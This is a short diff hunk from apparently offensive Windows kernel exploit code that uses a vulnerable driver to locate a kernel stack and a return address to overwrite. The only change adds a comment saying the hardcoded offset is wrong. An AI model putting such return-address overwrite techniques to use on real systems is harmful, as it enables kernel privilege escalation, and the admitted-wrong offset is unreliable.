@@ -39,7 +39,7 @@ UINT64 stackbasefinder(VulnerableDriver& driver, UINT64 ethread, const kerneloff
 
 UINT64 targetretaddress(VulnerableDriver& driver, UINT64 stackbase, UINT64 ntobase, const kerneloffsets& offsets) {
     //this should find the return address of the apcinterrupt call so we can overwrite it on our stack. 
-    UINT64 targetOffset = 0x6aeb1b; //make this dynamic later TODO
+    UINT64 targetOffset = 0x6aeb1b; //make this dynamic later TODO //bc its freakign WRONG
 
     UINT64 targetret = ntobase + targetOffset;
 
